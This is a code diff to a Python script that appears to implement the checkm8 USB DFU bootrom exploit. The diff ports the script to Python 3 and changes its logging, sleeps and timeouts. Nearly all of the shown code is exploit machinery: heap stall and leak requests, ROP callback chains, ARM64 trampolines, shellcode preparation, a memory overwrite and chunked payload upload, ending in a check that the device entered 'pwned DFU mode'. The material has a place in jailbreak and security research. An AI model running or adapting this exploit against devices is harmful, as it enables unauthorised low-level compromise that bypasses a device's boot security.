@@ -1,10 +1,9 @@
-import os
-
-def log_ts(msg):
-    print(f"[{time.strftime("%H:%M:%S")}] {msg}")
 import array, ctypes, os, struct, sys, time
 import usb
 import dfu
+
+def log_ts(msg):
+    print("[%s] %s" % (time.strftime("%H:%M:%S"), msg))
 
 # Must be global so garbage collector never frees it
 request = None
@@ -41,10 +40,8 @@ def libusb1_async_ctrl_transfer(device, bmRequestType, bRequest, wValue, wIndex,
   transfer_ptr = libusb1_create_ctrl_transfer(device, request, request_timeout)
   assert usb.backend.libusb1._lib.libusb_submit_transfer(transfer_ptr) == 0
 
-  # Let the setup URB complete on high-speed USB before cancelling (host-specific
-  # fix: cancelling immediately after submit can drop the exploit setup packet
-  # before it ever reaches DFU on this machine).
-  time.sleep(0.001)
+  while time.time() - start < timeout / 1000.0:
+    pass
 
   # Prototype of libusb_cancel_transfer is missing from pyusb
   usb.backend.libusb1._lib.libusb_cancel_transfer.argtypes = [ctypes.POINTER(usb.backend.libusb1._libusb_transfer)]
@@ -52,7 +49,7 @@ def libusb1_async_ctrl_transfer(device, bmRequestType, bRequest, wValue, wIndex,
 
 def libusb1_no_error_ctrl_transfer(device, bmRequestType, bRequest, wValue, wIndex, data_or_wLength, timeout):
   try:
-    device.ctrl_transfer(bmRequestType, bRequest, wValue, wIndex, data_or_wLength, timeout)
+    return device.ctrl_transfer(bmRequestType, bRequest, wValue, wIndex, data_or_wLength, timeout)
   except usb.core.USBError as e:
     log_ts('USB transfer raised %s (backend_error_code=%s): %s' % (type(e).__name__, getattr(e, 'backend_error_code', 'unknown'), str(e)))
     pass
@@ -60,8 +57,8 @@ def libusb1_no_error_ctrl_transfer(device, bmRequestType, bRequest, wValue, wInd
 def usb_rop_callbacks(address, func_gadget, callbacks):
   data = b''
   for i in range(0, len(callbacks), 5):
-    block1 = ''
-    block2 = ''
+    block1 = b''
+    block2 = b''
     for j in range(5):
       address += 0x10
       if j == 4:
@@ -80,15 +77,15 @@ def usb_rop_callbacks(address, func_gadget, callbacks):
 # TODO: assert we are within limits
 def asm_arm64_branch(src, dest):
   if src > dest:
-    value = 0x18000000 - (src - dest) / 4
+    value = 0x18000000 - (src - dest) // 4
   else:
-    value = 0x14000000 + (dest - src) / 4
+    value = 0x14000000 + (dest - src) // 4
   return struct.pack('<I', value)
 
 # TODO: check if start offset % 4 would break it
 # LDR X7, [PC, #OFFSET]; BR X7
 def asm_arm64_x7_trampoline(dest):
-  return '47000058E0001FD6'.decode('hex') + struct.pack('<Q', dest)
+  return bytes.fromhex('47000058E0001FD6') + struct.pack('<Q', dest)
 
 # THUMB +0 [0xF000F8DF, ADDR]  LDR.W   PC, [PC]
 # THUMB +2 [0xF002F8DF, ADDR]  LDR.W   PC, [PC, #2]
@@ -122,7 +119,7 @@ def prepare_shellcode(name, constants=[]):
 
   return shellcode[:placeholders_offset] + struct.pack(fmt % len(constants), *constants)
 
-def stall(device):   libusb1_async_ctrl_transfer(device, 0x80, 6, 0x304, 0x40A, 'A' * 0xC0, 0.00001)
+def stall(device):   libusb1_async_ctrl_transfer(device, 0x80, 6, 0x304, 0x40A, b'A' * 0xC0, 0.00001)
 def leak(device):    libusb1_no_error_ctrl_transfer(device, 0x80, 6, 0x304, 0x40A, 0xC0, 1)
 def no_leak(device): libusb1_no_error_ctrl_transfer(device, 0x80, 6, 0x304, 0x40A, 0xC1, 1)
 
@@ -492,9 +489,7 @@ def exploit():
   dfu.usb_reset(device)
   dfu.release_device(device)
 
-  # Over USB/IP (WSL), re-enumeration after usb_reset races the usbip re-attach;
-  # 5s is too tight. 30s gives the host watcher time to re-attach the device.
-  device = dfu.acquire_device(timeout=30)
+  device = dfu.acquire_device()
   device.serial_number
   libusb1_async_ctrl_transfer(device, 0x21, 1, 0, 0, b'A' * 0x800, 0.0001)
   libusb1_no_error_ctrl_transfer(device, 0x21, 4, 0, 0, 0, 0)
@@ -502,7 +497,7 @@ def exploit():
 
   time.sleep(0.5)
 
-  device = dfu.acquire_device(timeout=30)
+  device = dfu.acquire_device()
   log_ts('Stage 4/6: Sending stall, 1 leak, overwrite, and shellcode payload...')
   usb_req_stall(device)
   if config.large_leak is not None:
@@ -510,16 +505,16 @@ def exploit():
   else:
     for i in range(config.leak):
       usb_req_leak(device)
-  ret_ow = libusb1_no_error_ctrl_transfer(device, 0, 0, 0, 0, config.overwrite, 1000)
+  ret_ow = libusb1_no_error_ctrl_transfer(device, 0, 0, 0, 0, config.overwrite, 100)
   log_ts('Overwrite transfer (%d bytes) result: %s' % (len(config.overwrite), str(ret_ow)))
   for i in range(0, len(payload), 0x800):
-    ret_pl = libusb1_no_error_ctrl_transfer(device, 0x21, 1, 0, 0, payload[i:i+0x800], 1000)
+    ret_pl = libusb1_no_error_ctrl_transfer(device, 0x21, 1, 0, 0, payload[i:i+0x800], 100)
     log_ts('Payload upload chunk (%d bytes) result: %s' % (min(0x800, len(payload)-i), str(ret_pl)))
   log_ts('Stage 5/6: Final USB reset and reopening DFU handle...')
   dfu.usb_reset(device)
   dfu.release_device(device)
 
-  device = dfu.acquire_device(timeout=30)
+  device = dfu.acquire_device()
   if 'PWND:[checkm8]' not in device.serial_number:
     print('ERROR: Exploit failed. Device did not enter pwned DFU Mode.')
     sys.exit(1)
